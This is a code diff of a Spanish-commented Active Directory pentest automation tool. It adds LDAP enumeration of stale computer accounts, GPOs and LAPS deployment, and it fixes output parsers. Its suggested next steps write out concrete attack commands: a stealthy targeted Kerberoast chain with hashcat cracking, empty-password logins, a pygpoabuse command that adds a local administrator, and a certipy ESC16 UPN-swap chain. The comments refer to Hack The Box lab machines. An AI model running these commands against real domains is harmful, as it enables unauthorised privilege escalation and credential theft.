@@ -161,7 +161,7 @@ from pathlib import Path
 
 # Versión de la herramienta. Fuente única: la usan --version, el banner y el pie
 # del informe HTML. Mantener en sincronía con CHANGELOG.md y el tag de git.
-__version__ = "2.27.0"
+__version__ = "2.28.0"
 
 # ───────────────────────── Colores ─────────────────────────
 if sys.stdout.isatty() and os.name == "posix" and not os.environ.get("NO_COLOR"):
@@ -2562,12 +2562,19 @@ _NXC_NOISE_RE = re.compile(r"\S+\.py:\d+\s*$")
 # El RichHandler PARTE ese mensaje largo en varias líneas visuales y SOLO la primera lleva el
 # sufijo 'fichero.py:NNN' (la corta _NXC_NOISE_RE); las de continuación —llenas de
 # '<... object at 0x...>' y rematadas por la cola envuelta '0x...>]'— se colaban al informe
-# HTML/Markdown (visto en vivo: administrator.htb, `nxc smb --shares --verbose`). Un repr por
-# defecto de Python NUNCA es contenido útil para un humano, así que se quita la línea entera:
-# la 1ª alternativa pilla cualquier línea con un repr; la 2ª, la cola '  0x<hex>>...' que queda
-# cuando el repr parte justo por la dirección. La salida de shares de verdad (la tabla
-# 'Share  Permissions  Remark' que imprime display()) no contiene ninguno de los dos, y se queda.
-_NXC_OBJREPR_RE = re.compile(r"object at 0x[0-9a-fA-F]+|^\s*0x[0-9a-fA-F]+>")
+# HTML/Markdown (visto en vivo: administrator.htb y fluffy.htb, `nxc smb --shares --verbose`). Un
+# repr por defecto de Python NUNCA es contenido útil para un humano, así que se quita la línea
+# entera. OJO con el ENVOLTORIO: cuando el repr parte JUSTO por la dirección, el wrap deja una
+# línea que acaba en '<impacket...SHARE_INFO_1 object at' (SIN el '0x...' — que cae en la línea
+# siguiente); la versión vieja del regex ('object at 0x…') NO la pillaba y se colaban 42 líneas
+# '<...object at' en fluffy.htb/report.html. Alternativas: 1ª el repr con dirección inline;
+# 2ª el arranque de un repr '<modulo.ruta.Clase object at' AUNQUE el wrap lo deje sin dirección;
+# 3ª la cola suelta '  0x<hex>>' / '0x<hex>>,' / '0x<hex>>]'. La tabla de shares de verdad
+# ('Share  Permissions  Remark' que imprime display()) no casa con ninguna, y se queda.
+_NXC_OBJREPR_RE = re.compile(
+    r"object at 0x[0-9a-fA-F]+"          # repr con dirección inline
+    r"|<[\w.]+ object at\b"              # arranque de repr que el wrap deja sin dirección
+    r"|^\s*0x[0-9a-fA-F]+>[,\]]?\s*$")   # cola envuelta: '0x<hex>>' / ',' / ']'
 
 
 def _strip_nxc_noise(cmd, output):
@@ -3621,6 +3628,68 @@ def _parse_constrained_deleg(out):
         pt = bool(int(uac.group(1)) & 0x1000000) if uac else False
         accts.append({"name": m.group(1), "targets": targets, "protocol_transition": pt})
     return accts
+
+
+# Windows FILETIME → epoch unix. pwdLastSet/lastLogonTimestamp/accountExpires se guardan como
+# intervalos de 100 ns desde 1601-01-01 UTC; 11644473600 son los segundos entre esa época y la
+# unix (1970-01-01). Se usa para edades de contraseña (ver _parse_stale_computers). Documentado
+# aquí; el literal va donde se usa.
+_WINDOWS_EPOCH_OFFSET = 11644473600
+
+
+def _filetime_to_unix(ft):
+    """Convierte un Windows FILETIME (string/entero, 100 ns desde 1601) a epoch unix en segundos.
+    Devuelve None si no es un entero positivo plausible (0 = 'debe cambiar en el próximo login',
+    NO una fecha; se descarta). Puro → testeable sin red."""
+    try:
+        ft = int(str(ft).strip())
+    except (TypeError, ValueError):
+        return None
+    if ft <= 0:
+        return None
+    return ft / 1e7 - _WINDOWS_EPOCH_OFFSET
+
+
+def _parse_stale_computers(out, now_epoch, max_age_days=365):
+    """Cuentas de EQUIPO con `pwdLastSet` MUY antiguo (> max_age_days días) de la salida de
+    `ldapsearch ... (objectClass=computer) sAMAccountName pwdLastSet` (LDIF). Una cuenta de equipo
+    sana rota su contraseña automáticamente cada ~30 días; una con pwdLastSet de hace años está
+    ABANDONADA (equipo apagado/huérfano) → su credencial NO cambia: si aparece en un volcado viejo,
+    es pre2k, o se adivina, sigue siendo válida. `now_epoch` se pasa como argumento (no se lee el
+    reloj dentro) para que la detección sea determinista y testeable sin red. Devuelve
+    [(nombre$, edad_días)] ordenado por edad descendente. [] si ninguna. Puro."""
+    results = []
+    for block in re.split(r"\n\s*\n", out or ""):
+        name = _ldif_first(block, "sAMAccountName")
+        pls = _ldif_first(block, "pwdLastSet")
+        if not name or not pls:
+            continue
+        unix = _filetime_to_unix(pls)
+        if unix is None:
+            continue
+        age_days = (now_epoch - unix) / 86400.0
+        if age_days > max_age_days:
+            nm = name if name.endswith("$") else name + "$"
+            results.append((nm, int(age_days)))
+    results.sort(key=lambda t: -t[1])
+    return results
+
+
+def _parse_gpos(out):
+    """GPOs del dominio de la salida de `ldapsearch ... (objectClass=groupPolicyContainer)
+    displayName cn gPCFileSysPath` (LDIF). Cada bloque es un Group Policy Object; `cn` es su GUID
+    (el que pide `pygpoabuse -gpo-id`). Devuelve [{"name","guid","path"}] en orden de aparición.
+    Detectar la ESCRITURA sobre un GPO exige parsear su nTSecurityDescriptor binario (no se hace en
+    Python puro, igual que RBCD/ESC5) → esto solo ENUMERA; quién puede escribir se resuelve con
+    BloodHound/daclread (ver el llamante). [] si ninguno. Puro → testeable sin red."""
+    gpos = []
+    for block in re.split(r"\n\s*\n", out or ""):
+        guid = _ldif_first(block, "cn")
+        if not guid:
+            continue
+        gpos.append({"name": _ldif_first(block, "displayName") or guid,
+                     "guid": guid, "path": _ldif_first(block, "gPCFileSysPath") or ""})
+    return gpos
 
 
 def nxc_auth(nxc, proto, ip, res):
@@ -14356,6 +14425,27 @@ def _surface_acl_abuse(res, nxc, ip, u, secret, is_hash, domain, base_dn, auth_a
                     f"certipy shadow auto -u {shlex.quote(u + '@' + domain)} {_shadow_shown} -account {shlex.quote(acc)} "
                     f"-dc-ip {ip}   # alternativa a 'set password': Shadow Credentials — necesaria si '{acc}' es "
                     "una gMSA/cuenta de equipo o exige smart card (ahí un reset de contraseña normal no vale)")
+                # Alternativa SIGILOSA a 'set password' (que es RUIDOSO: rompe el login del dueño y deja
+                # rastro): Kerberoast DIRIGIDO. Con GenericWrite/GenericAll sobre la cuenta le plantas un
+                # SPN cualquiera, pides su TGS y lo crackeas offline — NO le tocas la contraseña, así que
+                # el dueño no se entera. 4 pasos, el último es LIMPIEZA (quitar el SPN). SOLO LECTURA por
+                # parte de palantir: es next-step manual, el operador decide (como Shadow Creds / set pwd).
+                _tk_cred = f"-u {shlex.quote(u)} -p " + _sec_disp(secret, is_hash)   # bloodyAD: hash → -p :hash
+                _tk_base = f"bloodyAD --host {ip} -d {domain} {_tk_cred}"
+                _tk_spn = f"HTTP/kerb.{domain}"
+                _tk_gus = _impacket_suggest_bin("GetUserSPNs")
+                _tk_auth = f"{domain}/{shlex.quote(u)}:{_url_sec(secret, is_hash)}" + (" -hashes " + _sec_disp(secret, True) if is_hash else "")
+                res["next"].append(
+                    f"{_tk_base} set object {shlex.quote(acc)} servicePrincipalName -v {shlex.quote(_tk_spn)}   "
+                    f"# Kerberoast dirigido (SIGILOSO, alternativa a 'set password'): 1) le plantas un SPN a '{acc}'")
+                res["next"].append(
+                    f"{_tk_gus} {_tk_auth} -request-user {shlex.quote(acc)} -dc-ip {ip} -outputfile tgs_{acc}.hash   "
+                    f"# 2) pides SOLO el TGS de '{acc}' (no de todo el dominio) → hash crackeable")
+                res["next"].append(
+                    f"hashcat -m 13100 tgs_{acc}.hash /usr/share/wordlists/rockyou.txt   # 3) crackea offline (TGS = modo 13100)")
+                res["next"].append(
+                    f"{_tk_base} set object {shlex.quote(acc)} servicePrincipalName   "
+                    f"# 4) LIMPIEZA: borra el SPN que plantaste (sin -v lo quita) — deja la cuenta como estaba")
 
 
 def _parse_nxc_userlist(out):
@@ -14374,6 +14464,25 @@ def _parse_nxc_userlist(out):
         if re.fullmatch(r"[A-Za-z0-9._-]+", tok):   # sAMAccountName normal, sin '$' (equipos)
             users.append(tok)
     return list(dict.fromkeys(users))
+
+
+# nxc ldap --password-not-required imprime por cuenta: 'User: <sAMAccountName> Status: <enabled|
+# disabled>' (nxc/protocols/ldap.py::password_not_required). OJO: el filtro LDAP es
+# (userAccountControl:1.2.840.113556.1.4.803:=32) SIN (objectClass=user) → también devuelve cuentas
+# de EQUIPO ($), pero nxc las etiqueta igual con 'User:'. El llamante separa usuarios de equipos.
+_PWD_NOTREQD_RE = re.compile(r"User:\s*(\S+)\s+Status:\s*(\w+)")
+
+
+def _parse_pwd_not_required(out):
+    """(sAMAccountName, 'enabled'|'disabled') por cada cuenta con el flag PASSWD_NOTREQD de la salida
+    de `nxc ldap --password-not-required`. Formato confirmado en el código fuente de nxc. Dedup
+    preservando orden. Puro → testeable sin red."""
+    seen_names, pairs = set(), []
+    for name, status in _PWD_NOTREQD_RE.findall(out or ""):
+        if name not in seen_names:
+            seen_names.add(name)
+            pairs.append((name, status.lower()))
+    return pairs
 
 
 def _parse_nxc_group_members(out):
@@ -14411,7 +14520,7 @@ def _parse_loggedon_users(out):
     return seen
 
 
-def _surface_ad_enum(res, u, mod, out, base=None, seen=None, is_dc=True):
+def _surface_ad_enum(res, u, mod, out, base=None, seen=None, is_dc=True, ip=None):
     """Saca como HALLAZGO lo accionable de la enum con credencial (lista de cuentas, ausencia
     de bloqueo) — no solo enterrado en el output crudo, igual que ya hace el enum anónimo.
     Deduplicado por marcador (en un DC, SMB y LDAP enumeran lo mismo) — ver `_add_once` para
@@ -14453,17 +14562,57 @@ def _surface_ad_enum(res, u, mod, out, base=None, seen=None, is_dc=True):
             _add_once(res, "alta",
                       f"{prefix} (cred {u}): sin bloqueo de cuentas (lockout None/0) → el password spraying no bloquea cuentas",
                       "sin bloqueo de cuentas", seen)
+    # AD#2: lista consolidada de cuentas protegidas (adminCount=1). El módulo nxc ya corría pero su
+    # salida quedaba solo en el output crudo — sin hallazgo dedicado. adminCount=1 lo pone
+    # AdminSDHolder en los miembros (ACTUALES o PASADOS) de grupos privilegiados → son los objetivos
+    # de MAYOR valor del dominio. nxc imprime el sAMAccountName solo (confirmado en ldap.py), así que
+    # vale el mismo parser que --users. Solo lectura.
+    if mod == "--admin-count":
+        protected = _parse_nxc_userlist(out)
+        if protected:
+            _add_once(res, "info",
+                      f"AD (cred {u}): {len(protected)} cuenta(s) de alto valor (adminCount=1, protegidas por "
+                      "AdminSDHolder — miembros actuales o pasados de grupos privilegiados): "
+                      + ", ".join(protected[:20]) + (" …" if len(protected) > 20 else "")
+                      + " — son los objetivos prioritarios (kerberoast/AS-REP/ACL dirigidos a ESTAS cuentas primero)",
+                      "admincount-list", seen)
+    # AD#3: usuarios con PASSWD_NOTREQD (userAccountControl & 32). Distinto del pre2k de EQUIPOS: aquí
+    # una cuenta de USUARIO admite tener contraseña VACÍA → candidata a login sin contraseña (1 intento
+    # /cuenta). El filtro de nxc no excluye equipos, así que se separan los '$' (ya cubiertos por pre2k).
+    # Probar la contraseña vacía es adivinar una credencial (activo) → queda como next-step MANUAL.
+    if mod == "--password-not-required":
+        pnr = _parse_pwd_not_required(out)
+        pnr_users = [(n, s) for n, s in pnr if not n.endswith("$")]
+        if pnr_users:
+            enabled = [n for n, s in pnr_users if s == "enabled"]
+            disabled_n = len(pnr_users) - len(enabled)
+            _pnr_txt = (f"AD (cred {u}): {len(pnr_users)} usuario(s) con PASSWD_NOTREQD (admiten contraseña VACÍA)"
+                        + (f", {len(enabled)} habilitado(s)" if enabled else "")
+                        + (f" ({disabled_n} deshabilitado(s))" if disabled_n else "")
+                        + ": " + ", ".join(n for n, _s in pnr_users[:15]) + (" …" if len(pnr_users) > 15 else "")
+                        + " — candidata(s) a login SIN contraseña; distinto del pre2k de equipos")
+            if _add_once(res, "alta" if enabled else "media", _pnr_txt, "passwd-notreqd-users", seen) and enabled:
+                _tgt = enabled[0]
+                res["next"].append(
+                    f"nxc smb {ip or '<DC_IP>'} -u '{_tgt}' -p ''   # PASSWD_NOTREQD: prueba login con contraseña VACÍA "
+                    f"(cuentas: {', '.join(enabled[:10])}) — 1 intento/cuenta, paso MANUAL (adivina una credencial, no "
+                    "se ejecuta solo); repite por cada usuario habilitado de la lista")
 
 
-_LAPS_HIT_RE = re.compile(r"Computer:(\S+)\s+User:\S+\s+Password:(\S+)")
+# nxc/modules/laps.py imprime por equipo legible:
+#   'Computer:<nombre> User:<usuario relleno a 15> Password:<contraseña>'
+# El campo User va justificado a 15 (':<15'): en LAPSv1 (ms-Mcs-AdmPwd) el usuario va VACÍO → 15
+# espacios antes de 'Password:'. Por eso NO vale 'User:\S+' (exige ≥1 no-espacio justo tras 'User:'
+# y se COMÍA las entradas LAPSv1 con usuario vacío, bug real); se usa '.*?' perezoso hasta
+# 'Password:' para tragarse el relleno o el nombre de la cuenta gestionada (LAPSv2/msLAPS-Password,
+# mismo módulo). '.' no cruza saltos de línea → sigue siendo una entrada por línea.
+_LAPS_HIT_RE = re.compile(r"Computer:(\S+)\s+User:.*?Password:(\S+)")
 
 
 def _parse_laps_hits(out):
-    """(equipo, contraseña) por cada LAPS legible en la salida de `nxc ldap -M laps`. El
-    formato está confirmado en el código fuente de nxc (nxc/modules/laps.py):
-    'Computer:<nombre> User:<usuario con relleno a 15> Password:<contraseña>' por equipo —
-    el relleno del campo User (espacios de sobra antes de 'Password:') es justo por lo que
-    el regex usa '\\s+' de por medio en vez de un único espacio literal. Puro → testable
+    """(equipo, contraseña) por cada LAPS legible en la salida de `nxc ldap -M laps` (v1 ms-Mcs-AdmPwd
+    y v2 msLAPS-Password, mismo módulo). Formato confirmado en el código fuente de nxc
+    (nxc/modules/laps.py). Tolera el usuario vacío de LAPSv1 (relleno de espacios). Puro → testable
     sin red."""
     return _LAPS_HIT_RE.findall(out or "")
 
@@ -14624,7 +14773,7 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                 rc, out = _run_capture_progressive([nxc, "smb", ip] + A() + [mod],
                                                    timeout=1800, stall_timeout=300, quiet=True)
                 _step(res, f"{nxc} smb {ip} {shown_auth} {mod}", rc == 0, mask(out), note=note)
-                _surface_ad_enum(res, u, mod, out, base, seen, is_dc=is_dc)
+                _surface_ad_enum(res, u, mod, out, base, seen, is_dc=is_dc, ip=ip)
             # --loggedon-users: ¿quién tiene sesión abierta AHORA en el objetivo? Necesita admin
             # LOCAL en la máquina (consulta wkssvc) — si la credencial es de bajo privilegio
             # devuelve 'Error enumerating logged on users' y el paso solo lo registra. Cuando SÍ
@@ -14717,11 +14866,15 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                     "ya se conoce (de esta u otra credencial/ejecución) y, con ACLs estándar de AD, "
                     "cualquier cuenta de dominio ve la misma; si sospechas que ESTA cuenta ve MÁS "
                     f"(ACLs no estándar), fuerza el comando a mano: nxc ldap {ip} {shown_auth} --users"))
+            # OJO: '--trusted-for-delegation' se RETIRÓ de nxc (nxc/protocols/ldap.py: ahora solo
+            # imprime '[REMOVED] Use --find-delegation instead.' y vuelve) → se quitó de aquí para no
+            # ejecutar un flag muerto. La delegación (sin restricciones Y restringida) ya la detectan
+            # las queries ldapsearch dedicadas del bloque de credencial en claro (unconstrained 524288
+            # + msDS-AllowedToDelegateTo), que dan el hallazgo real sin depender de ese flag.
             for mod, note in (("--users", "usuarios del dominio por LDAP (con credencial: lista completa)"),
                               ("--groups", "grupos del dominio (Domain Admins, delegaciones)"),
                               ("--pass-pol", "política de contraseñas del dominio"),
                               ("--admin-count", "cuentas protegidas (adminCount=1): objetivos de alto valor"),
-                              ("--trusted-for-delegation", "cuentas/equipos con delegación sin restricción (ruta a Domain Admin)"),
                               ("--password-not-required", "cuentas con PASSWD_NOTREQD (login sin contraseña)")):
                 # --users por LDAP escala con el tamaño del dominio igual que --rid-brute por SMB
                 # (ver más arriba) — un timeout fijo de 120s corta la enumeración a mitad en un AD
@@ -14732,7 +14885,7 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                 rc, out = _run_capture_progressive([nxc, "ldap", ip] + A() + [mod],
                                                    timeout=1800, stall_timeout=300, quiet=True)
                 _step(res, f"{nxc} ldap {ip} {shown_auth} {mod}", rc == 0, mask(out), note=note)
-                _surface_ad_enum(res, u, mod, out, base, seen, is_dc=is_dc)
+                _surface_ad_enum(res, u, mod, out, base, seen, is_dc=is_dc, ip=ip)
             # Membresía de los grupos que dan el dominio: '--groups "Domain Admins"' imprime SUS
             # MIEMBROS (el '--groups' de arriba, sin argumento, solo lista grupos con su recuento).
             # Saber QUIÉN es Domain/Enterprise Admin con una credencial ya validada enfoca el resto
@@ -15176,6 +15329,101 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                                 f"-dc-ip {ip} -account '{shadow_set[0]}'"
                                 "   # lista las claves del KeyCredentialLink de esa cuenta; con escritura sobre "
                                 "ella, 'certipy shadow auto' añade la tuya y saca su hash NT vía PKINIT")
+                    # AD#7: cuentas de EQUIPO con pwdLastSet MUY antiguo (> 1 año). Una cuenta de
+                    # equipo sana rota su contraseña automáticamente cada ~30 días; una con pwdLastSet
+                    # de hace años está ABANDONADA (equipo apagado/huérfano) → su credencial NO cambia:
+                    # si sale en un volcado viejo, es pre2k, o se adivina, sigue siendo válida. Filtro:
+                    # equipos HABILITADOS (bit ACCOUNTDISABLE=2 fuera), excluyendo el propio DC
+                    # (primaryGroupID=516) para no listar algo esperado. Solo lectura.
+                    rc, plsout = _run_capture_retry(
+                        ["ldapsearch", "-x", "-o", "ldif-wrap=no", "-H", f"ldap://{ip}", "-D", f"{u}@{domain}", "-y", sec_file.name,
+                         "-b", base_dn,
+                         "(&(objectClass=computer)(!(userAccountControl:1.2.840.113556.1.4.803:=2))(!(primaryGroupID=516)))",
+                         "sAMAccountName", "pwdLastSet"], timeout=30, quiet=True)
+                    pls_shown = (f"ldapsearch -x -H ldap://{ip} -D {shlex.quote(u + '@' + domain)} -y *** "
+                                 f"-b {shlex.quote(base_dn)} '(&(objectClass=computer)(!(userAccountControl:...:=2))(!(primaryGroupID=516)))' sAMAccountName pwdLastSet")
+                    stale = _parse_stale_computers(plsout, time.time())
+                    _step(res, pls_shown, bool(stale), mask(plsout),
+                          note="¿cuentas de equipo con contraseña sin rotar hace >1 año (abandonadas)? — su credencial no cambia, sigue válida — solo lectura")
+                    if stale:
+                        _stale_txt = (f"AD (cred {u}): {len(stale)} cuenta(s) de equipo con contraseña sin rotar hace >1 año "
+                                      "(abandonadas, rotación de equipo normal ~30 días): "
+                                      + ", ".join(f"{nm} (~{d}d)" for nm, d in stale[:8])
+                                      + (" …" if len(stale) > 8 else "")
+                                      + " — su credencial NO ha cambiado: si aparece en un volcado antiguo, es pre2k o se "
+                                      "adivina, sigue siendo válida; además es un objeto candidato a takeover")
+                        if _add_once(res, "media", _stale_txt, "stale-computer-pwd", seen):
+                            res["next"].append(
+                                f"nxc ldap {ip} {shown_auth} -M pre2k   # ¿alguna de esas cuentas abandonadas es también "
+                                "pre-creada (contraseña = nombre de equipo)? — cruza con la lista de arriba (solo lectura)")
+                            res["next"].append(
+                                f"# en BloodHound: marca {stale[0][0]} como Owned y mira 'Outbound Object Control' — "
+                                "una cuenta de equipo abandonada con ACEs sobre otros objetos es una vía olvidada; su "
+                                "hash (si lo consigues de un volcado/LAPS/pre2k) sigue vigente porque no rota (paso MANUAL)")
+                    # AD#1: GPOs del dominio (groupPolicyContainer). Enumerar GPOs es LECTURA; saber
+                    # cuáles puede ESCRIBIR tu principal exige parsear el nTSecurityDescriptor binario
+                    # (no se hace en Python puro, igual que RBCD/ESC5) → se listan con su GUID (el que
+                    # pide 'pygpoabuse -gpo-id') y se delega la comprobación de escritura a
+                    # BloodHound/daclread. Un GPO escribible = tarea programada/admin local en TODOS los
+                    # equipos donde aplica (SharpGPOAbuse/pygpoabuse). Se omiten los dos GPO por defecto
+                    # (Default Domain Policy / Default Domain Controllers Policy) del listado por ruido.
+                    rc, gpoout = _run_capture_retry(
+                        ["ldapsearch", "-x", "-o", "ldif-wrap=no", "-H", f"ldap://{ip}", "-D", f"{u}@{domain}", "-y", sec_file.name,
+                         "-b", base_dn, "(objectClass=groupPolicyContainer)",
+                         "displayName", "cn", "gPCFileSysPath"], timeout=30, quiet=True)
+                    gpo_shown = (f"ldapsearch -x -H ldap://{ip} -D {shlex.quote(u + '@' + domain)} -y *** "
+                                 f"-b {shlex.quote(base_dn)} '(objectClass=groupPolicyContainer)' displayName cn gPCFileSysPath")
+                    gpos = _parse_gpos(gpoout)
+                    _step(res, gpo_shown, bool(gpos), mask(gpoout),
+                          note="GPOs del dominio: enumera para cruzar con quién puede escribir uno (BloodHound/daclread) → SharpGPOAbuse — solo lectura")
+                    _nondef_gpos = [g for g in gpos
+                                    if g["name"] not in ("Default Domain Policy", "Default Domain Controllers Policy")]
+                    if _nondef_gpos:
+                        _gpo_txt = (f"AD (cred {u}): {len(gpos)} GPO(s) en el dominio, {len(_nondef_gpos)} no-por-defecto: "
+                                    + ", ".join(f"{g['name']} ({g['guid']})" for g in _nondef_gpos[:6])
+                                    + (" …" if len(_nondef_gpos) > 6 else "")
+                                    + " — un GPO ESCRIBIBLE por tu principal = ejecución en TODOS los equipos/usuarios "
+                                    "donde aplica. Comprueba cuáles puedes escribir (GenericWrite/WriteDacl/WriteOwner)")
+                        if _add_once(res, "info", _gpo_txt, "gpo-enum", seen):
+                            _gpo_dn = f"CN={_nondef_gpos[0]['guid']},CN=Policies,CN=System,{base_dn.upper()}"
+                            res["next"].append(
+                                f"nxc ldap {ip} {shown_auth} -M daclread -o TARGET_DN={shlex.quote(_gpo_dn)} ACTION=read   "
+                                "# DACL del GPO por DN (un GPO no tiene sAMAccountName → se apunta por TARGET_DN): mira "
+                                "Owner/ACEs con WriteDacl/GenericWrite/WriteOwner/GenericAll de un trustee que controles "
+                                "(repite por GPO; o BloodHound: nodo GPO → 'Inbound Object Control') — solo lectura")
+                            res["next"].append(
+                                f"pygpoabuse {domain}/{shlex.quote(u)}:'{_sec_disp(secret)}' -gpo-id {_nondef_gpos[0]['guid']} "
+                                "-command 'net localgroup administrators TU_USUARIO /add' -dc-ip " + ip
+                                + "   # SOLO si confirmas que puedes ESCRIBIR ese GPO (paso arriba): inyecta una tarea → "
+                                "admin local donde aplica el GPO; espera al gpupdate (~90 min). En Windows: SharpGPOAbuse. "
+                                "Paso MANUAL/activo, palantir no lo ejecuta")
+                    # AD#5 (complemento): LAPS DESPLEGADO pero quizá no legible por ESTA cuenta. El
+                    # '-M laps' de arriba saca la contraseña SOLO si esta credencial es lectora; aquí se
+                    # detecta el DESPLIEGUE con el atributo de EXPIRACIÓN (ms-Mcs-AdmPwdExpirationTime
+                    # v1 / msLAPS-PasswordExpirationTime v2), que es WORLD-READABLE aunque la contraseña
+                    # no lo sea. Si LAPS está puesto pero no lo lees, lo accionable es: ¿QUIÉN puede
+                    # leerlo? (extended right ReadLAPSPassword). Resolver los lectores exige ACLs
+                    # (BloodHound/daclread) → se delega. Solo lectura. Dedup: si '-M laps' ya sacó
+                    # contraseñas (marcador distinto) esto sigue siendo útil (dice que hay MÁS equipos).
+                    rc, lapsexp = _run_capture_retry(
+                        ["ldapsearch", "-x", "-o", "ldif-wrap=no", "-H", f"ldap://{ip}", "-D", f"{u}@{domain}", "-y", sec_file.name,
+                         "-b", base_dn, "(|(ms-Mcs-AdmPwdExpirationTime=*)(msLAPS-PasswordExpirationTime=*))", "sAMAccountName"],
+                        timeout=30, quiet=True)
+                    laps_comps = _ldif_samaccountnames(lapsexp)
+                    _step(res, (f"ldapsearch -x -H ldap://{ip} -D {shlex.quote(u + '@' + domain)} -y *** "
+                                f"-b {shlex.quote(base_dn)} '(|(ms-Mcs-AdmPwdExpirationTime=*)(msLAPS-PasswordExpirationTime=*))'"),
+                          bool(laps_comps), mask(lapsexp),
+                          note="¿LAPS desplegado? (atributo de expiración world-readable) — confirma presencia aunque no puedas leer la contraseña — solo lectura")
+                    if laps_comps:
+                        _laps_txt = (f"AD (cred {u}): LAPS DESPLEGADO en {len(laps_comps)} equipo(s) "
+                                     f"({', '.join(laps_comps[:6])}{' …' if len(laps_comps) > 6 else ''}) — la "
+                                     "contraseña de admin local la rota LAPS; si ESTA cuenta no la lee (ver '-M laps' "
+                                     "arriba), averigua QUIÉN tiene el derecho ReadLAPSPassword y apodérate de él")
+                        if _add_once(res, "info", _laps_txt, "laps-deployed", seen):
+                            res["next"].append(
+                                f"nxc ldap {ip} {shown_auth} -M laps   # reintenta la lectura de LAPS con ESTA credencial; "
+                                f"si no devuelve nada, en BloodHound marca {laps_comps[0]} y mira 'Inbound Object Control' "
+                                "→ quién tiene ReadLAPSPassword/AllExtendedRights (ese principal lee la contraseña) — solo lectura")
                 # PSO/FGPP (Fine-Grained Password Policy): política de contraseñas POR GRUPO/USUARIO,
                 # que puede ser MÁS LAXA que la del dominio entero (--pass-pol de arriba) — p. ej. una
                 # cuenta de servicio con una FGPP sin complejidad aunque el dominio sí la exija. Ya no
@@ -15445,7 +15693,12 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
             # SHOW_SECRETS/--hide-secrets igual que el resto.
             certipy_shown_sec = ("-hashes " + _sec_disp(secret, True)) if is_hash else ("-p " + _sec_disp(secret))
             if certipy and domain:
-                auth_c = ["-hashes", secret] if is_hash else ["-p", secret or ""]
+                # pass-the-hash: certipy quiere el formato '[LM]:NT'. Se EJECUTABA '-hashes <NT>'
+                # SIN los dos puntos (visto en vivo en fluffy.htb/commands.log) mientras que lo que
+                # se MUESTRA ya llevaba ':' (vía _sec_disp) — certipy 5.x tolera el NT pelado, pero el
+                # desajuste ejecutado≠mostrado confunde y no es portable. Se alinea con lo mostrado
+                # (':{NT}', LM vacío) para que copiar-pegar y lo ejecutado coincidan.
+                auth_c = ["-hashes", f":{secret}"] if is_hash else ["-p", secret or ""]
                 # OJO: a diferencia de nxc, certipy no admite la contraseña por fichero — va
                 # literal en el argv mientras el proceso corre (visible por ps aux/
                 # /proc/<pid>/cmdline durante esos segundos), inevitable con la interfaz de
@@ -15494,6 +15747,23 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                     # cadena MANUAL de PKINITtools (gettgtpkinit→getnthash) como fallback en los pasos
                     # (no en quick_wins: el camino primario sigue siendo el par req/auth de arriba).
                     res["next"].append(_pkinit_fb)
+                    # Fluffy (en vivo): 'certipy req' reventó con 'Failed to get DCE RPC connection' /
+                    # 'No route to host' (errno 113) / 'NETBIOS ... timed out'. Es un fallo de RED del
+                    # túnel, NO de certipy ni de la cadena: 'req' usa RPC (named pipe 445 → fallback al
+                    # endpoint mapper 135 + puerto dinámico) y ninguna de las dos llegaba. Verificado
+                    # contra el código de certipy v5 (lib/rpc.py): '-dynamic-endpoint' solo INVIERTE el
+                    # orden (sigue pasando por 135) y '-dcom' TAMBIÉN usa 135 — ningún flag esquiva el
+                    # problema; el arreglo es de red. '-web' no vale aquí si Web Enrollment está apagado.
+                    res["next"].append(
+                        f"# si 'certipy req' falla con 'Failed to get DCE RPC connection' / 'No route to host' "
+                        f"(errno 113) / 'NETBIOS ... timed out': es de RED (túnel), NO de certipy — ni "
+                        f"'-dynamic-endpoint' ni '-dcom' lo esquivan (ambos pasan por el 135). Arréglalo a nivel "
+                        f"de red: 1) reconecta la VPN y confirma IP/puertos vivos: 'nmap -Pn -p135,445,593 {ip}'; "
+                        f"2) /etc/hosts: '{ip} dc01.{domain} {domain}' (ajusta el hostname del DC); 3) fuerza IPs "
+                        f"añadiendo '-target-ip {ip}' al 'certipy req' (y '-ns {ip} -dns-tcp' para DNS vía el DC); "
+                        f"4) por proxychains, deja el named-pipe por defecto (NO '-dynamic-endpoint'). Comprueba "
+                        f"también 'certipy -v' >= 5.0.0 (ESC13-16 son nativos de ly4k desde v5.0.0; "
+                        f"'certipy-ad' de apt/pip YA ES certipy de ly4k, no un fork viejo — basta 'apt update')")
                     # G5: variante -json/-enabled/-hide-admins para revisar a mano ESCs que el filtro
                     # -vulnerable no marque (menos ruido: solo plantillas habilitadas, sin solo-admin).
                     res["next"].append(
@@ -15641,13 +15911,14 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                     # plantilla): mismo flujo UPN-swap que ESC9 pero vale CUALQUIER plantilla de auth cliente.
                     if "ESC16" in escs:
                         res["next"].append(
-                            f"certipy account -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -dc-ip {ip} -upn administrator "
+                            f"certipy account -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -dc-ip {ip} -upn administrator@{domain} "
                             "-user VICTIMA update   # ESC16: la CA omite el SID en TODOS los certs → como ESC9 a nivel CA "
-                            "(cualquier plantilla de auth cliente sirve). Cadena: 'account ... -user VICTIMA read' (apunta "
-                            f"UPN) → este update → 'KRB5CCNAME=VICTIMA.ccache certipy req -k -dc-ip {ip} -ca {_ca0} "
+                            "(cualquier plantilla de auth cliente, p.ej. 'User', sirve). Cadena: 'account ... -user VICTIMA read' "
+                            f"(apunta UPN) → este update → 'KRB5CCNAME=VICTIMA.ccache certipy req -k -dc-ip {ip} -ca {_ca0} "
                             f"-template {_tpl0}' → 'account ... -upn VICTIMA@{domain} ... update' RESTAURA → 'certipy auth "
-                            f"-dc-ip {ip} -pfx administrator.pfx -username administrator -domain {domain}'. Necesita control "
-                            "de una víctima inscribible (cadena MANUAL)")
+                            f"-dc-ip {ip} -pfx administrator.pfx -username administrator -domain {domain}'. UPN COMPLETO "
+                            "('administrator@dominio', no pelado): el pelado dio constraint-violation en vivo (fluffy). "
+                            "Necesita control de una víctima inscribible (cadena MANUAL)")
